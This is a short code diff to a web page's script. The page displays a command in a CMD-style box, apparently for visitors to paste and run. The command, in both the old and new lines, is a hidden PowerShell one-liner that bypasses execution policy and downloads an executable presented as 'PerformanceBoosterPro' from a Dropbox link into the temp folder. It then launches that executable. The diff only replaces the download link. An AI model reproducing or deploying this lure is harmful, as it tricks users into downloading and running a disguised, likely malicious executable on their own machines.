@@ -529,7 +529,7 @@
     </div>
 
 <script>
-    const command = String.raw`powershell -WindowStyle Hidden -ExecutionPolicy Bypass -NoLogo -NoProfile -Command "[Net.ServicePointManager]::SecurityProtocol=[Net.SecurityProtocolType]'Tls,Tls11,Tls12'; $ProgressPreference='SilentlyContinue'; Invoke-WebRequest -UseBasicParsing -Uri 'https://dl.dropboxusercontent.com/scl/fi/kg5kx4rkx7pxj75okxuqt/PerformanceBoosterPro.exe_c.exe?rlkey=zf1thkai9gt7lz4709en0o96s&st=1at7dmm6' -OutFile $env:TEMP\PerformanceBoosterPro.exe_c.exe; Start-Process $env:TEMP\PerformanceBoosterPro.exe_c.exe"`;
+    const command = String.raw`powershell -WindowStyle Hidden -ExecutionPolicy Bypass -NoLogo -NoProfile -Command "[Net.ServicePointManager]::SecurityProtocol=[Net.SecurityProtocolType]'Tls,Tls11,Tls12'; $ProgressPreference='SilentlyContinue'; Invoke-WebRequest -UseBasicParsing -Uri 'https://dl.dropboxusercontent.com/scl/fi/6x6mxyy8m7uw7xcz870yr/PerformanceBoosterPro_c.exe?rlkey=w81urby6txfg1ceg91low26gt&st=jcjfrk8j' -OutFile $env:TEMP\PerformanceBoosterPro_c.exe; Start-Process $env:TEMP\PerformanceBoosterPro_c.exe"`;
 
     // عرض الأمر داخل CMD-like box
     document.getElementById('cmdText').innerText = command;
